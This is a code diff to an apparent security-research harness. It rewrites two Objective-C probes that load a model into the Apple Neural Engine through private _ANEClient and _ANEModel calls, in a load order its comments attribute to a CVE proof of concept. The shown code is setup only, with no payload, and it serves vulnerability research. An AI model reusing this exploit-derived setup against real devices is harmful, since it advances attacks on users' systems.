@@ -3742,31 +3742,37 @@ static void ane_req_probe(void)
     Class ANEModel  = NSClassFromString(@"_ANEModel");
     if (!ANEClient || !ANEModel) { sum_line("anereq: classes missing"); return; }
 
-    // stage + load hwx (same as anehwx baseline)
-    NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:
-                     @"ane_hwx.macho"];
-    NSString *res = [[NSBundle mainBundle] pathForResource:@"ane_hwx"
-                                                     ofType:@"bin"];
-    if (!res) { sum_line("anereq: resource missing"); return; }
-    NSData *orig = [NSData dataWithContentsOfFile:res];
-    if (!orig || orig.length < 0x1000) { sum_line("anereq: bad blob"); return; }
-    [orig writeToFile:tmp atomically:YES];
+    // load MIL model via correct sequence: modelAtURLWithSourceURL +
+    // compileModel + doLoadModel (CVE-2026-43748 PoC order). programHandle
+    // comes from doLoadModel; modelAtURL:key:/loadModel: alone gave ph=0.
+    NSString *model_dir = [[NSBundle mainBundle] pathForResource:@"model"
+                                                            ofType:nil];
+    if (!model_dir) { sum_line("anereq: model dir missing"); return; }
+    NSURL *url = [NSURL fileURLWithPath:model_dir isDirectory:YES];
+    NSString *key = @"XVRC27/mach_msg_min/model.anehash";
+    NSDictionary *opts = @{
+        @"kANEFModelCacheIdentifierUsingSourceURLKey": @YES,
+        @"kANEFCompilationInitiatedByE5MLKey": @YES,
+        @"kANEFCompilerOptionsFilenameKey": @"options.plist",
+        @"kANEFModelType": @"kANEFModelMIL",
+        @"kANEFNetPlistFilenameKey": @"model.mil",
+    };
     id anec = [ANEClient performSelector:@selector(sharedConnection)];
     if (!anec) { sum_line("anereq: no sharedConnection"); return; }
-    NSURL *url = [NSURL fileURLWithPath:tmp];
-    id md = [ANEModel performSelector:@selector(modelAtURL:key:)
-                       withObject:url withObject:@""];
+    id md = ((id (*)(id,SEL,id,id,id,id))objc_msgSend)(
+        ANEModel, @selector(modelAtURLWithSourceURL:sourceURL:key:cacheURLIdentifier:),
+        url, url, key, nil);
     if (!md) { sum_line("anereq: modelAtURL nil"); return; }
-    NSMutableDictionary *opts = [NSMutableDictionary dictionary];
-    [opts setValue:tmp forKey:@"kANEFIsInMemoryModelTypeKey"];
     NSError *err = nil;
     ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
-        anec, @selector(loadModel:options:qos:error:),
-        md, opts, 2, &err);
+        anec, @selector(compileModel:options:qos:error:), md, opts, 2, &err);
+    err = nil;
+    ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+        anec, @selector(doLoadModel:options:qos:error:), md, opts, 2, &err);
     unsigned long long ph = [[md valueForKey:@"programHandle"]
                              unsignedLongLongValue];
-    sum_line("anereq: load ok=%llu handle=%#llx err=%@",
-             ph != 0, ph, err.localizedDescription);
+    sum_line("anereq: load handle=%#llx err=%@", ph,
+             err.localizedDescription);
     if (!ph) { log_line("[i] anereq: no programHandle, skip\n"); return; }
 
     // surfaces
@@ -4144,29 +4150,39 @@ static void ane_safe_probe(void)
     Class ANEModel  = NSClassFromString(@"_ANEModel");
     if (!ANEClient || !ANEModel) { sum_line("anesafe: classes missing"); return; }
 
-    NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:
-                     @"ane_hwx.macho"];
-    NSString *res = [[NSBundle mainBundle] pathForResource:@"ane_hwx"
-                                                     ofType:@"bin"];
-    if (!res) { sum_line("anesafe: resource missing"); return; }
-    NSData *orig = [NSData dataWithContentsOfFile:res];
-    if (!orig || orig.length < 0x1000) { sum_line("anesafe: bad blob"); return; }
-    [orig writeToFile:tmp atomically:YES];
+    // Correct load sequence (from CVE-2026-43748 PoC): model dir with
+    // model.mil+options.plist+weights1.bin, modelAtURLWithSourceURL,
+    // compileModel FIRST, then doLoadModel, then programHandle.
+    NSString *model_dir = [[NSBundle mainBundle] pathForResource:@"model"
+                                                            ofType:nil];
+    if (!model_dir) { sum_line("anesafe: model dir missing"); return; }
+    NSURL *model_url = [NSURL fileURLWithPath:model_dir isDirectory:YES];
+    NSString *key = @"XVRC27/mach_msg_min/model.anehash";
+    NSDictionary *opts = @{
+        @"kANEFModelCacheIdentifierUsingSourceURLKey": @YES,
+        @"kANEFCompilationInitiatedByE5MLKey": @YES,
+        @"kANEFCompilerOptionsFilenameKey": @"options.plist",
+        @"kANEFModelType": @"kANEFModelMIL",
+        @"kANEFNetPlistFilenameKey": @"model.mil",
+    };
     id anec = [ANEClient performSelector:@selector(sharedConnection)];
     if (!anec) { sum_line("anesafe: no sharedConnection"); return; }
-    NSURL *url = [NSURL fileURLWithPath:tmp];
-    id md = [ANEModel performSelector:@selector(modelAtURL:key:)
-                       withObject:url withObject:@""];
+    // modelAtURLWithSourceURL:sourceURL:key:cacheURLIdentifier:
+    id md = ((id (*)(id,SEL,id,id,id,id))objc_msgSend)(
+        ANEModel, @selector(modelAtURLWithSourceURL:sourceURL:key:cacheURLIdentifier:),
+        model_url, model_url, key, nil);
     if (!md) { sum_line("anesafe: modelAtURL nil"); return; }
-    NSMutableDictionary *opts = [NSMutableDictionary dictionary];
-    [opts setValue:tmp forKey:@"kANEFIsInMemoryModelTypeKey"];
     NSError *err = nil;
-    ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
-        anec, @selector(loadModel:options:qos:error:),
-        md, opts, 2, &err);
+    BOOL cok = ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+        anec, @selector(compileModel:options:qos:error:), md, opts, 2, &err);
+    sum_line("anesafe: compile ok=%d err=%@", cok,
+             err.localizedDescription);
+    err = nil;
+    BOOL lok = ((BOOL (*)(id,SEL,id,id,unsigned,NSError**))objc_msgSend)(
+        anec, @selector(doLoadModel:options:qos:error:), md, opts, 2, &err);
     unsigned long long ph = [[md valueForKey:@"programHandle"]
                              unsignedLongLongValue];
-    sum_line("anesafe: load handle=%#llx err=%@", ph,
+    sum_line("anesafe: load ok=%d handle=%#llx err=%@", lok, ph,
              err.localizedDescription);
     if (!ph) { log_line("[i] anesafe: no programHandle, skip\n"); return; }
 
